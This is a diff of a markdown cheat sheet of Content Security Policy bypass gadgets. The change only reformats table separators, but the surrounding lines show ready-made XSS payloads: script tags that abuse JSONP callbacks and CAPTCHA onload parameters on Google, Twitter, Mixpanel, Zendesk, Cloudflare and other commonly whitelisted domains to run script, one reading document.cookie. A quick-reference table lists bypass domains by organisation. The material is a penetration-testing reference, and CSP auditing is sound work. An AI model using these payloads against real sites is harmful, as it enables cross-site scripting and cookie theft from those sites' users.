@@ -31,7 +31,7 @@ CSP whitelist for 3rd-party domain → script exec vector when whitelisted hosts
 ### Google Domains
 
 | Domain | Payload |
-|--------|---------|
+| -------- | --------- |
 | `accounts.google.com` | `<script src="https://accounts.google.com/o/oauth2/revoke?callback=alert(1337)"></script>` |
 | `apis.google.com` | `<script src="https://apis.google.com/complete/search?client=chrome&q=x&callback=alert"></script>` |
 | `clients1.google.com` | `<script src="https://clients1.google.com/complete/search?callback=alert&q=PIC&nolabels=t&client=youtube&ds=yt"></script>` |
@@ -52,7 +52,7 @@ CSP whitelist for 3rd-party domain → script exec vector when whitelisted hosts
 ### Social Media and Content Platforms
 
 | Domain | Payload |
-|--------|---------|
+| -------- | --------- |
 | `api.twitter.com` | `<script src="https://api.twitter.com/1/statuses/oembed.json?url=https://x.com/jack/status/20&callback=alert"></script>` |
 | `api.tumblr.com` | `<script src="https://api.tumblr.com/v2/blog/zoeappleseed.tumblr.com/posts/photo?tag=seed&offset=0&api_key=msIByDvkVk3gSr360nq2vmTkKIAvW4gNTB2dUYkvIO9NLwyxNy&jsonp=alert"></script>` |
 | `api.flickr.com` | `<script src="https://api.flickr.com/services/feeds/photos_friends.gne?user_id=44979707@N00&friends=0&display_all=1&format=json&jsoncallback=alert"></script>` |
@@ -67,7 +67,7 @@ CSP whitelist for 3rd-party domain → script exec vector when whitelisted hosts
 ### Analytics, Ad Tech, and Marketing
 
 | Domain | Payload |
-|--------|---------|
+| -------- | --------- |
 | `api.mixpanel.com` | `<script src="https://api.mixpanel.com/track/?callback=alert(1337)"></script>` |
 | `pubads.g.doubleclick.net` | `<script src="https://pubads.g.doubleclick.net/gampad/ads?gdfp_req=1&output=json_html&callback=alert&impl=fifs&json_a=1&..."></script>` |
 | `mc.yandex.ru` | `<script src="https://mc.yandex.ru/watch/9528925/1?wmode=5&callback=alert"></script>` |
@@ -76,7 +76,7 @@ CSP whitelist for 3rd-party domain → script exec vector when whitelisted hosts
 ### SaaS, CRM, and Business Tools
 
 | Domain | Payload |
-|--------|---------|
+| -------- | --------- |
 | `forms.hubspot.com` | `<script src="https://forms.hubspot.com/embed/v3/form/2059467/2e1a1b5b-27bb-447d-aac4-0b87c1e88fec?callback=alert"></script>` |
 | `support.zendesk.com` | `<script src="https://support.zendesk.com/accounts/reminder?callback=alert(window.location)//"></script>` |
 | `api.wordpress.org` | `<script src="https://api.wordpress.org/stats/plugin/1.0/?slug=x&callback=alert"></script>` |
@@ -85,7 +85,7 @@ CSP whitelist for 3rd-party domain → script exec vector when whitelisted hosts
 ### Other JSONP Domains
 
 | Domain | Payload |
-|--------|---------|
+| -------- | --------- |
 | `api.bing.com` | `<script src="https://api.bing.com/osjson.aspx?query=x&JsonType=callback&JsonCallback=alert"></script>` |
 | `api.duckduckgo.com` | `<script src="https://api.duckduckgo.com/?q=x&callback=alert&format=json"></script>` |
 | `api.ipify.org` | `<script src="https://api.ipify.org/?format=jsonp&callback=alert(1)//"></script>` |
@@ -250,7 +250,7 @@ Domains: `gstatic.com`, `ssl.gstatic.com`, `s.ytimg.com`, `kendo.cdn.telerik.com
 ## 13. Onload Callback on Security / CAPTCHA Scripts
 
 | Domain | Payload |
-|--------|---------|
+| -------- | --------- |
 | `challenges.cloudflare.com` | `<script src="https://challenges.cloudflare.com/turnstile/v0/api.js?onload=alert"></script>` |
 | `hcaptcha.com` | `<script src="https://hcaptcha.com/1/api.js?onload=alert&render=explicit"></script>` |
 | `recaptcha.net` | `<script src="https://recaptcha.net/recaptcha/api.js?onload=alert"></script>` |
@@ -277,7 +277,7 @@ alert(document.cookie)({"error":"token_revoked"})
 ## Quick-Reference: Domains by Organization
 
 | Organization | Domains with Bypass Gadgets |
-|--------------|-----------------------------|
+| -------------- | ----------------------------- |
 | Google | `accounts.google.com`, `apis.google.com`, `clients1.google.com`, `gstatic.com`, `maps.googleapis.com`, `recaptcha.net`, `translate.google.com`, `www.googleapis.com`, `www.googletagmanager.com` |
 | Microsoft | `dev.virtualearth.net`, `statics.teams.cdn.office.net`, `www.bing.com`, `www.microsoft.com` |
 | CDN Providers | `cdn.jsdelivr.net`, `cdnjs.cloudflare.com`, `unpkg.com`, `cdn.bootcdn.net` |
